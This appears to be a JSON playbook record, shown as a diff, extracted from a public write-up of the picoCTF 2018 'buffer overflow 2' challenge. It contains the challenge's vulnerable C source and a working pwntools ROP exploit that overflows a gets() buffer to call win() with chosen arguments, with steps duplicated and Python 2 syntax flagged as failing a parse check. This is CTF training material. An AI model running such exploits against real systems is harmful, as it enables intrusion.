@@ -1,0 +1,170 @@
+{
+  "id": "dvd848-ctfs-09dbeef5dd27",
+  "technique_id": "TECH-52D5DB8578B805B2",
+  "name": "buffer overflow 2",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "https",
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Alright, this time you'll need to control some arguments. Can you get the flag from this program?",
+  "concept": "Alright, this time you'll need to control some arguments. Can you get the flag from this program?",
+  "objective": "Reproduce the documented solution for buffer overflow 2 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/buffer%20overflow%202.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/buffer overflow 2.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:32.441987+00:00",
+    "content_sha256": "c2d8abc894bb131d7951b1311386d24ef66e4aa4963015d80b37a81b69d630b1",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "aaa9e2534c802d1dcae2ddd19f1fffc2da7a9b2cb55714aa1f790a2c75f7cb91",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-2>, line 54)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/buffer%20overflow%202.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/buffer%20overflow%202.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:32.442021+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "buffer overflow 2",
+      "buffer_overflow",
+      "picoCTF"
+    ],
+    "services": [
+      "https",
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Alright, this time you'll need to control some arguments. Can you get the flag from this program?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 100\n#define FLAGSIZE 64\n\nvoid win(unsigned int arg1, unsigned int arg2) {\n  char buf[FLAGSIZE];\n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(buf,FLAGSIZE,f);\n  if (arg1 != 0xDEADBEEF)\n    return;\n  if (arg2 != 0xDEADC0DE)\n    return;\n  printf(buf);\n}\n\nvoid vuln(){\n  char buf[BUFSIZE];\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  puts(\"Please enter your string: \");\n  vuln();\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "We need to overflow the local buffer in the vuln() function and build the stack so that we return to win() with the two arguments it's expecting. Here's how to do it manually (this is a great tutorial): However, pwntools has a ROP class that does all the hard work: Output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"vuln\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/buffer-overflow-2_2_46efeb3c5734b3787811f1d377efbefa/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Please enter your string:\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n\tos.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n\n\tproc = process(get_process_path())\n\tpayload = cyclic(150)\n\tsend_payload(proc, payload)\n\tproc.wait()\n\toffset = cyclic_find(proc.corefile.eip)\n\tlog.info(\"Overflow offset: {}\".format(offset))\n\treturn offset\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ne = ELF(get_process_path())\ncontext.binary = e.path\noffset = get_overflow_offset()\n\nr = ROP(e)\nr.win(0xDEADBEEF, 0xDEADC0DE)\n\nprint r.dump()\n\npayload = fit({offset: str(r)})\n\np = get_process(args.ssh_user)\nsend_payload(p, payload)\nprint p.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "# cyclic 1000 | ./vuln\nPlease enter your string: \naaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaazaabbaabcaabdaabeaabfaabgaabhaabiaabjaabkaablaabmaabnaaboaabpaabqaabraabsaabtaabuaabvaabwaabxaabyaabzaacbaaccaacdaaceaacfaacgaachaaciaacjaackaaclaacmaacnaacoaacpaacqaacraacsaactaacuaacvaacwaacxaacyaaczaadbaadcaaddaadeaadfaadgaadhaadiaadjaadkaadlaadmaadnaadoaadpaadqaadraadsaadtaaduaadvaadwaadxaadyaadzaaebaaecaaedaaeeaaefaaegaaehaaeiaaejaaekaaelaaemaaenaaeoaaepaaeqaaeraaesaaetaaeuaaevaaewaaexaaeyaaezaafbaafcaafdaafeaaffaafgaafhaafiaafjaafkaaflaafmaafnaafoaafpaafqaafraafsaaftaafuaafvaafwaafxaafyaafzaagbaagcaagdaageaagfaaggaaghaagiaagjaagkaaglaagmaagnaagoaagpaagqaagraagsaagtaaguaagvaagwaagxaagyaagzaahbaahcaahdaaheaahfaahgaahhaahiaahjaahkaahlaahmaahnaahoaahpaahqaahraahsaahtaahuaahvaahwaahxaahyaahzaaibaaicaaidaaieaaifaaigaaihaaiiaaijaaikaailaaimaainaaioaaipaaiqaairaaisaaitaaiuaaivaaiwaaixaaiyaaizaajbaajcaajdaajeaajfaajgaajhaajiaajjaajkaajlaajma\n...\nroot@kali:/media/sf_CTFs/pico/buffer_overflow_2# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/buffer_overflow_2/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RE",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Alright, this time you'll need to control some arguments. Can you get the flag from this program?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 100\n#define FLAGSIZE 64\n\nvoid win(unsigned int arg1, unsigned int arg2) {\n  char buf[FLAGSIZE];\n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(buf,FLAGSIZE,f);\n  if (arg1 != 0xDEADBEEF)\n    return;\n  if (arg2 != 0xDEADC0DE)\n    return;\n  printf(buf);\n}\n\nvoid vuln(){\n  char buf[BUFSIZE];\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  puts(\"Please enter your string: \");\n  vuln();\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "We need to overflow the local buffer in the vuln() function and build the stack so that we return to win() with the two arguments it's expecting. Here's how to do it manually (this is a great tutorial): However, pwntools has a ROP class that does all the hard work: Output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"vuln\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/buffer-overflow-2_2_46efeb3c5734b3787811f1d377efbefa/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Please enter your string:\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n\tos.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n\n\tproc = process(get_process_path())\n\tpayload = cyclic(150)\n\tsend_payload(proc, payload)\n\tproc.wait()\n\toffset = cyclic_find(proc.corefile.eip)\n\tlog.info(\"Overflow offset: {}\".format(offset))\n\treturn offset\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ne = ELF(get_process_path())\ncontext.binary = e.path\noffset = get_overflow_offset()\n\nr = ROP(e)\nr.win(0xDEADBEEF, 0xDEADC0DE)\n\nprint r.dump()\n\npayload = fit({offset: str(r)})\n\np = get_process(args.ssh_user)\nsend_payload(p, payload)\nprint p.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "# cyclic 1000 | ./vuln\nPlease enter your string: \naaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaazaabbaabcaabdaabeaabfaabgaabhaabiaabjaabkaablaabmaabnaaboaabpaabqaabraabsaabtaabuaabvaabwaabxaabyaabzaacbaaccaacdaaceaacfaacgaachaaciaacjaackaaclaacmaacnaacoaacpaacqaacraacsaactaacuaacvaacwaacxaacyaaczaadbaadcaaddaadeaadfaadgaadhaadiaadjaadkaadlaadmaadnaadoaadpaadqaadraadsaadtaaduaadvaadwaadxaadyaadzaaebaaecaaedaaeeaaefaaegaaehaaeiaaejaaekaaelaaemaaenaaeoaaepaaeqaaeraaesaaetaaeuaaevaaewaaexaaeyaaezaafbaafcaafdaafeaaffaafgaafhaafiaafjaafkaaflaafmaafnaafoaafpaafqaafraafsaaftaafuaafvaafwaafxaafyaafzaagbaagcaagdaageaagfaaggaaghaagiaagjaagkaaglaagmaagnaagoaagpaagqaagraagsaagtaaguaagvaagwaagxaagyaagzaahbaahcaahdaaheaahfaahgaahhaahiaahjaahkaahlaahmaahnaahoaahpaahqaahraahsaahtaahuaahvaahwaahxaahyaahzaaibaaicaaidaaieaaifaaigaaihaaiiaaijaaikaailaaimaainaaioaaipaaiqaairaaisaaitaaiuaaivaaiwaaixaaiyaaizaajbaajcaajdaajeaajfaajgaajhaajiaajjaajkaajlaajma\n...\nroot@kali:/media/sf_CTFs/pico/buffer_overflow_2# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/buffer_overflow_2/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RE",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:32.800707+00:00",
+  "updated_at": "2026-11-26T14:20:04.084439+00:00"
+}
